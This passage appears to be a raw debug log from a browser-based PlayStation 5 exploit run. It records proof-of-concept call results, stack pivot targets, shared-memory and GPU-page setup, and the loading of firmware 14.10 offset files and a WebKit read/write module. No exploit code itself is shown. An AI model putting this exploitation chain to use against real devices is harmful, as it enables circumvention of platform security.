+2041|[LOG] beacon SH_CALL op=shm_open|path=SHM_ANON|flags=O_RDWR
+2042|[LOG] beacon SH_R5 mlock=0|errno=0|done=1
+2043|[LOG] beacon SH_CALL op=ftruncate|fd=8|len=0x4000
+2044|[LOG] beacon PACKED_SELF_READ branch=dash|idx=1512|weakTarget=0x0000001001acf5d0|backingTarget=0x000000100015c348|backing=0x000000100027a640|markerTarget=0x000000100027a6e8|markerExpected=28000063000000000000000000000000|markerRead=28000063000000000000000000000000|packedA=0x000000100027a690|packedRestored=1|checks=72|faceCleanup=1|cacheEntryRetained=1|oneLoadOnly=1
+2045|[LOG] beacon POC_RESULT round=4|idx=1|tag=call1|ret=0x0000000820261258
+2046|[LOG] beacon SETTER_RETURN pass=2|round=5|returned=1
+2047|[LOG] beacon POC_RESULT round=5|idx=1|tag=call1|ret=0x0000000820261258
+2048|[LOG] beacon SH_CALL op=paint_path|len=7
+2049|[LOG] beacon PC_PRE pass=2|mode=pivot|round=6|target=0x0000000818c9021e|stage=0x00000010003a6000
+2050|[LOG] beacon POC_RESULT round=4|idx=0|tag=call0|ret=0x0000000000000000
+2051|[LOG] beacon SH_CALL op=touch|addr=0x5c9000|val=0x4343434343434343|warn=first_touch_of_gpu_page_MAP_SHARED
+2052|[LOG] beacon POC_RESULT round=2|idx=0|tag=call0|ret=0x0000000000000005
+2053|[LOG] beacon PC_PRE pass=2|mode=pivot|round=1|target=0x0000000818c9021e|stage=0x00000010003a6000
+2054|[LOG] beacon POC_RESULT round=3|idx=1|tag=call1|ret=0x0000000820261258
+2055|[LOG] beacon PC_PRE pass=2|mode=pivot|round=4|target=0x0000000818c9021e|stage=0x00000010003a6000
+2056|[LOG] beacon POC_RESULT round=6|idx=1|tag=call1|ret=0x0000000820261258
+2057|[LOG] beacon PC_PRE pass=0|mode=capture|target=0x0000000818c901fb|stage=0x00000010003a6000
+2058|[LOG] beacon POC ret=0x00000002005c4000
+2059|[LOG] beacon SETTER_RETURN pass=2|round=2|returned=1
+2060|[LOG] beacon PC_PRE pass=2|mode=pivot|round=5|target=0x0000000818c9021e|stage=0x00000010003a6000
+2061|[LOG] beacon SETTER_RETURN pass=2|round=6|returned=1
+2062|[LOG] beacon PC_PRE pass=2|mode=pivot|round=2|target=0x0000000818c9021e|stage=0x00000010003a6000
+2063|[LOG] beacon POC_RESULT round=1|idx=1|tag=call1|ret=0x0000000000000119
+2064|[LOG] beacon POC_RESULT round=5|idx=0|tag=call0|ret=0x00000002005c8000
+2065|[LOG] beacon SETTER_RETURN pass=2|returned=1
+2066|[LOG] beacon POC_RESULT round=2|idx=1|tag=call1|ret=0x0000000820261258
+2067|[LOG] beacon SETTER_RETURN pass=2|round=1|returned=1
+2068|[LOG] beacon SH_R2 shm_open=8|errno=0|done=1
+2069|[LOG] beacon SETTER_RETURN pass=0|returned=1
+2070|[LOG] beacon POC_RESULT round=3|idx=0|tag=call0|ret=0x0000000000000008
+2071|[LOG] beacon PC_PRE pass=2|mode=pivot|target=0x0000000818c9021e|stage=0x00000010003a6000
+2072|[LOG] beacon SH_SETUP page=0x5c4000|done=1
+2073|[LOG] beacon SH_R4 S=0x5c8000|errno=0|done=1
+2074|[LOG] beacon SH_R3 ftruncate=0|errno=0|done=1
+2075|[LOG] beacon SETTER_RETURN pass=2|round=3|returned=1
+2076|[LOG] beacon PC_PRE pass=2|mode=pivot|round=3|target=0x0000000818c9021e|stage=0x00000010003a6000
+2077|[LOG] beacon SETTER_RETURN pass=1|returned=1
+2078|[LOG] beacon PC_PRE pass=2|mode=pivot|round=7|target=0x0000000818c9021e|stage=0x00000010003a6000
+2079|[LOG] beacon SH_R1 open_gc=5|errno=0|done=1
+2080|[LOG] beacon PIVOT_POST pivot=0x00000007ef88a658|result=0x0000011900000000|delta=0
+2081|[LOG] beacon SH_CALL op=open|path=page|flags=O_RDWR
+2082|[LOG] beacon POC_RESULT round=1|idx=0|tag=call0|ret=0x0063672f7665642f
+2083|[LOG] beacon SH_WRITE readback=ok|done=1
+2084|[LOG] GET /document/en/ps5/ 200
+2085|[LOG] GET /document/en/ps5/src/main.js?v=1797394799541 200
+2086|[LOG] GET /document/en/ps5/src/core.js?v=1797394799590 200
+2087|[LOG] GET /document/en/ps5/src/firmware/offsets/14.10.js?v=1797394799590 200
+2088|[LOG] GET /document/en/ps5/src/firmware/calibration/14.10.js?v=1797394799590 200
+2089|[LOG] GET /document/en/ps5/src/firmware/impl.js?v=1797394799590 200
+2090|[LOG] GET /document/en/ps5/src/webkit/arw.js?v=1797394799590 200
